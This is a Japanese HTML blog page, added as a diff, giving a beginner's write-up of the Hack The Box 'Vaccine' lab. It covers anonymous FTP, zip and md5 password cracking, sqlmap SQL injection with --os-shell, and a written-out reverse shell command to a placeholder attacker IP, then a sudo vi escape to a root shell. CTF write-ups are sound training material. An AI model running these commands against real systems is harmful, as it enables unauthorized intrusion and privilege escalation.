@@ -1,0 +1,254 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta name="description" content="WriteUp: HTB - Vaccine" />
+  <meta name="keywords" content="HTB, writeup, CTF, Security, セキュリティ, john the ripper, sqlmap, sql injection, sqlインジェクション, zip2john, vi, リバースシェル" />
+  <meta n人のe="author" content="ROY OZAKI">
+  <title>WriteUp: HTB - Vaccine</title>
+  <!-- OGP (Open Graph Protocol) for X/Twitter etc -->
+  <meta property="og:title" content="WriteUp: HTB - Vaccine" />
+  <meta property="og:description" content="Very Easy, FTP, nmap" />
+  <meta property="og:image" content="https://tech.royozaki.net/tech/jp/HTB_vaccine_top.png" />
+  <meta property="og:url" content="https://tech.royozaki.net/tech/jp/writeup_HTB_Vaccine.html" />
+  <meta property="og:type" content="article" />
+  <meta name="twitter:card" content="summary_large_image" />
+  <!-- Google's supporting meta tags below -->
+  <meta name="description" content="WriteUp: HTB - Vaccine" />
+  <meta name="robots" content="max-snippet:-1, max-image-preview:large, max-video-preview:-1" />
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <!-- Google Adsense -->
+  <script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-6593327951155350" crossorigin="anonymous"></script>
+  <!-- Google tag (gtag.js) -->
+  <script async src="https://www.googletagmanager.com/gtag/js?id=G-TKS9L511D0"></script>
+  <script>
+        window.dataLayer = window.dataLayer || [];
+            function gtag(){dataLayer.push(arguments);}
+        gtag('js', new Date());
+
+        gtag('confiTKS9L511D0');
+  </script>
+  <style>
+    body {
+      font-family: 'Consolas', 'Segoe UI', monospace;
+      background-color: #0f111a;
+      color: #e0e0e0;
+      margin: 0;
+      padding: 0;
+    }
+
+    header {
+      margin-bottom: 2rem;
+    }
+
+    .header-image {
+      width: 100%;
+     max-width: 1200px;
+      height: auto;
+      max-height: 400px;
+      display: block;
+      margin: 0 auto;
+      object-fit: contain;
+    }
+
+    main {
+      max-width: 880px;
+      margin: 0 auto;
+      padding: 2rem;
+      background-color: #1a1c29;
+      border-left: 6px solid #ff9900;
+      box-shadow: 0 0 20px rgba(255, 153, 0, 0.2);
+    }
+
+    h1, h2 {
+      color: #ff9900;
+    }
+
+    h1 {
+      font-size: 1.8em;
+      margin-top: 0;
+    }
+
+    h2 {
+      margin-top: 2rem;
+      font-size: 1.4em;
+      border-bottom: 1px dashed #ff9900;
+      padding-bottom: 0.2em;
+    }
+
+    p, ul {
+      font-size: 1em;
+      line-height: 1.8;
+    }
+
+    ul {
+      padding-left: 1.5em;
+    }
+
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      margin-top: 1rem;
+      background-color: #13141f;
+    }
+
+    th, td {
+      border: 1px solid #ff9900;
+      padding: 0.75em;
+    }
+
+    th {
+      background-color: #ff9900;
+      color: #000;
+    }
+
+    code, pre {
+      background: #111318;
+      color: #ff9900;
+      padding: 1em;
+      border-radius: 5px;
+      display: block;
+      overflow-x: auto;
+      font-size: 0.95em;
+      margin-top: 1em;
+    }
+
+    .note {
+      background-color: #20252e;
+      border-left: 5px solid #ffeb3b;
+      padding: 1em;
+      margin: 1.5em 0;
+      color: #fff9c4;
+    }
+  </style>
+</head>
+<body>
+  <header>
+    <image src="./HTB_vaccine_top.png" alt="HTB - Vaccine" class="header-image" />
+  </header>
+  <main>
+    <h1>WriteUp: HTB - Vaccine</h1>
+
+    <h2>はじめに</h2>
+    <p>こんにちは。CTF初心者のロイといいます。<br>
+    今回は HTB の Vaccine（Very Easy）を解いたので、WriteUpを残しておきます。<br>
+    解法だけでなく、なるべく思考の過程を残したいと思っていますので、ご参考になれば幸いです。</p>
+
+    <h2>TASK 1: SSHとHTTP以外に動いているサービスは何？</h2>
+    <p>これはnmapを使えばいいですね。</p>
+    <image src="./HTB_vaccine_nmap.png" alt="HTB vaccine nmap" class="header-image" />
+    <p>答えは FTP ですね。</p>
+
+    <h2>Task 2: このサービスには、どんなパスワードでもログイン可能な特定のユーザー名があります。それは何？</h2>
+    <p>ググるだけですね。</p>
+    <p>答えは anonymous ですね。</p>
+
+    <h2>TASK 3: このサービスでダウンロードしたファイル名は？</h2>
+    <p>FTPでanonymousでログインして、lsコマンドを実行します。</p>
+    <image src="./HTB_vaccine_ftp.png" alt="HTB vaccine FTP" class="header-image" />
+    <p>答えは backup.zip ですね。</p>
+
+    <h2>TASK 4: このファイルを開くために、John The Ripper(パスワードクラッキングツール)と一緒に使うスクリプトは何？</h2>
+    <p>答えは zip2john ですね。</p>
+
+    <p>まず、backup.zipをダウンロードしましょうか。</p>
+    <image src="./HTB_vaccine_backup.png" alt="HTB vaccine backup" class="header-image" />
+    <p>ダウンロードしたら、zip2johnコマンドでパスワードのハッシュ値を取得します。</p>
+    <image src="./HTB_vaccine_zip2john.png" alt="HTB vaccine zip2john" class="header-image" />
+    <p>次に、johnコマンドでパスワードをクラッキングします。</p>
+    <image src="./HTB_vaccine_john.png" alt="HTB vaccine john" class="header-image" />
+    <p>パスワードを使って、backup.zipを解凍します。</p>
+    <image src="./HTB_vaccine_unzip.png" alt="HTB vaccine unzip" class="header-image" />
+
+    <h2>TASK 5: そのWebサイトのadminユーザーのパスワードは何？</h2>
+    <p>backup.zipを解答したら、index.phpとstyle.cssが出てきました。</p>
+    <p>index.phpにadminでgrepしてみます。</p>
+    <image src="./HTB_vaccine_admin.png" alt="HTB vaccine admin" class="header-image" />
+    <p>index.phpのコードを読むと、adminのパスワードはmd5でハッシュ化されているようです。</p>
+    <p>md5で復元したいと思います。</p>
+    <image src="./HTB_vaccine_md5.png" alt="HTB vaccine md5" class="header-image" />
+    <p>答えは qwerty789 ですね。</p>
+    <p>これで、adminのパスワードがわかりました。</p>
+    <p>httpのGUIからadminでログインしてみますかね。</p>
+    <image src="./HTB_vaccine_login.png" alt="HTB vaccine login" class="header-image" />
+    <p>ログインできました。</p>
+    <image src="./HTB_vaccine_login_success.png" alt="HTB vaccine login success" class="header-image" />
+    
+    <h2>TASK 6: SQLインジェクションでコマンド実行するためのsqlmapのオプションはどれ？</h2>
+    <p>これはググり問題です。</p>
+    <p></p>sqlmapのオプションは、--os-shell ですね。</p>
+    <p>sqlmapは、SQLインジェクションを自動で検出して、コマンド実行までしてくれるツールです。</p>
+
+    <h2>TASK 7: postgresユーザーがrootとしてsudoで実行できるプログラムはどれ？</h2>
+    <p>えーと、まずはsqlmapを使ってSQLインジェクションを進めますか。</p>
+    <p>adminユーザーでログインした状態で、sqlmapを使うためにrequest.txtを作ります。</p>
+    <p>こんな感じ</p>
+    <image src="./HTB_vaccine_request.png" alt="HTB vaccine request" class="header-image" />
+    <p>Cookieの値はブラウザの開発者ツールからコピーしてます。</p>
+    <p>それでは、sqlmap使っていきますか。先ほどの--os-shellオプションを使います。</p>
+    <image src="./HTB_vaccine_sqlmap.png" alt="HTB vaccine sqlmap" class="header-image" />
+    <image src="./HTB_vaccine_sqlmap2.png" alt="HTB vaccine sqlmap2" class="header-image" />
+    <p>シェルのプロンプトが来ましたね（中身ようわからんけど）。</p>
+    <p>いくつかコマンドを打ってみます（pwd, id, sudo -l）。</p>
+    <image src="./HTB_vaccine_sqlmap3.png" alt="HTB vaccine sqlmap3" class="header-image" />
+    <p>コマンド打ててますねー<br>
+      でも、肝心のsudo -lの結果が何も返ってこない。。。</p>
+    <p>※ちなみに、ここで上にcdしまくって、user.txtを発見できますが、TASK7に解答しないことにはuser flagを解答できんのです。</p>
+    <p>なぜ、sudo -lの結果が返ってこないか、ChatGPTに聞いてみました。</p>
+    <p>端末が存在せず、単なるコマンド実行インタフェースとなるため、インタラクティブな機能が欠落しているためとのこと。そのため、sudo -lでパスワード入力がいるような対話的なコマンドは実行できないとのこと。</p>
+    <p>うーん、つまり、ちゃんとした端末を用意する必要があるということですね。</p>
+    <p>そういうときは、リバースシェルを使うらしいです。<br>
+    簡単に言うと、攻撃ターゲット側から攻撃者端末にシェルを渡す感じ？</p>
+    <p>手順としては、下記です。</p>
+    <pre>
+      1. 攻撃者端末でnc -lvnp 4444
+          $ sudo nc -lvnp 4444<br>
+      2. sqlmapで--os-cmdオプションを使って、リバースシェルを実行する
+          $ sqlmap -r request.txt --os-cmd="bash -c 'bash -i >& /dev/tcp/攻撃者IP/4444 0>&1'"<br>
+      3. 攻撃者端末に接続されるので、攻撃者端末側の設定を調整する
+          $ python3 -c 'import pty; pty.spawn("/bin/bash")'
+          $ Ctl-Z
+          $ stty raw -echo
+          $ fg
+          $ export TERM=xterm<br>
+      4. 対話的なコマンドも実行できるようになる
+          $ sudo -l
+    </pre>
+    
+    <p>実際にやってみたところ、sudo -lでパスワードを求められますが、パスワードがわからない。。。</p> 
+    <p>パスワードを探します。<br>
+      ありましたよ。</p>
+    <image src="./HTB_vaccine_passwd.png" alt="HTB vaccine passwd" class="header-image" />
+    <p>では、あらためて sudo -l します。</p>
+    <image src="./HTB_vaccine_sudo.png" alt="HTB vaccine sudo" class="header-image" />
+    <p>このTASK7の答えは vi でした。（長かったよ）</p>
+
+    <h2>SUBMIT FLAG: user flagを提出せい</h2>
+    <p>user flagはもう簡単です。まさぐるだけですよ。</p>
+    <image src="./HTB_vaccine_user_flag.png" alt="HTB vaccine user flag" class="header-image" />
+
+    <h2>SUBMIT FLAG: root flagを提出せい</h2>
+    <p>root権限を手に入れないとですねぇ？</p>
+    <p>さきほどのsudo -lで、viがroot権限で実行できることがわかりました。</p>
+    <p>これは、viのコマンドモードを使ってroot権限のシェルを取得するってやつですね！</p>
+    <p>viを実行して、コマンドモードに入ります。</p>
+    <image src="./HTB_vaccine_vi.png" alt="HTB vaccine vi" class="header-image" />
+    <p>コマンドモードに入ったら、:を押して、コマンドを入力します。</p>
+    <p>コマンドは、:!/bin/sh です。</p>
+    <image src="./HTB_vaccine_vi_cmd.png" alt="HTB vaccine vi cmd" class="header-image" />
+    <p>これで、root権限のシェルが取得できました。</p>
+    <p>あとは、root権限でroot.txtを取得して、flagを提出するだけです。</p>
+    <image src="./HTB_vaccine_root_flag.png" alt="HTB vaccine root flag" class="header-image" />
+    <p>これで、root flagを提出できました！</p>
+    
+
+  </main>
+  <div>
+    <div class="site-title"><a href="https://tech.royozaki.net/tech/jp/" rel="home">TECH BLOG BY OZAKI</a></div>
+  </div>
+  <footer>
+    <p>&copy; 2025 ROY OZAKI. All rights reserved.</p>
+  </footer>
+</body>
+</html>
